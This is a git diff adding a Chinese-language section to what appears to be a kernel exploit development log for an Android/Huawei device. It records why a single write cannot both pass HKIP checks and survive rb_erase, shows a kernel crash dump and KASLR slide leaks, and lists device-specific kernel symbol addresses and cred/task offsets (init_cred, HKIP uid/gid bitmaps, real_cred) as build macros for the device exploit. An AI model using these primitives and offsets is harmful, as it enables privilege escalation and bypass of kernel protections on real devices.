@@ -1224,3 +1224,43 @@ QEMU 的 AF_PACKET+pagemap+`/dev/kmsg` 是 root-only，设备不可用。
 2 个 16 KiB 对象**（`S+0`、`S+0x4000`），两处都写 `PG(target)`、读哪条命中哪条，
 绕开 `SLAB_FREELIST_RANDOM`。但需要**两块**已知页（S1 假锁、S2 pipe bufs）
 ⇒ 需要两个不同 slab 的 mm 泄漏并在**同一次 groom** 里都丢弃（未验证，待测）。
+
+---
+
+## 九·二十八补、写原语"一条写同时满足 HKIP 放行与 rb_erase 安全"——**结构性不可能**
+
+由 `capture` 做 A/B 验证（`scapq-hkip1-r1`）：把两笔 HKIP 位图写换成一笔
+`*(u64 *)(task+0x5F8) = (u64)getpid() << 32` **会崩**：
+
+```
+PC is at rb_erase_cached+0xcc
+x0 = 0x000000cf00000000        /* = 207<<32，正是写进去的值 */
+fault addr = 0xcf00000010      /* = 该值 + 0x10 */
+```
+
+原因：这条写原语的**"值"同时被 `rb_erase` 当作 `__rb_parent_color` 解引用**（`parent = value & ~3`），
+所以 `value` 必须是**可解引用的内核指针**；而 "低 32 位=0 + 高 32 位=tgid" 与
+"内核指针高字节恒为 0xff" 互斥 ⇒ 一笔同时满足两者在数学上不可能。
+
+反过来，原来的**两笔位图写成立**正是利用了"内核指针第 5 字节恒为 0xff"来置位、
+并让母指针落在 `empty_zero_page`。⇒ **保留现有 2 笔位图写，不要再试省这一笔。**
+
+同轮副产物：捕获第 3 次独立复现（`SLIDE=0xc71400000`，`kallsyms MATCH`，
+`random_table` 算出的 slide 与之一致 `agree=1`）。
+
+### 设备构建的交接（`work/diag/progress-A.md`）
+
+不用改代码，只用 `-D` 覆盖：
+
+| 宏 | 设备值（`work/ota/Image-hma.kallsyms`） |
+|---|---|
+| `GL_LINK_RT_SCHED_CLASS` | `0xffffff800a35b430` |
+| `GL_LINK_RANDOM_TABLE` | `0xffffff800b662220` |
+| `GL_LINK_INIT_CRED` | `0xffffff800b3d4060` |
+| `GL_LINK_EMPTY_ZERO_PAGE` | `0xffffff800b873000` |
+| `GL_LINK_HKIP_UID` / `GL_LINK_HKIP_GID` | `0xffffff800ba71000` / `0xffffff800ba72000` |
+| `GL_TASK_PID_OFF` | `0x5f8` |
+| `GL_OFF_REAL_CRED` / `GL_OFF_CRED` | `0x7a8` / `0x7b0` |
+| `GL_OFF_MM_OWNER` | `0x328` |
+
+设备侧读回仍走 B 的管道通道。
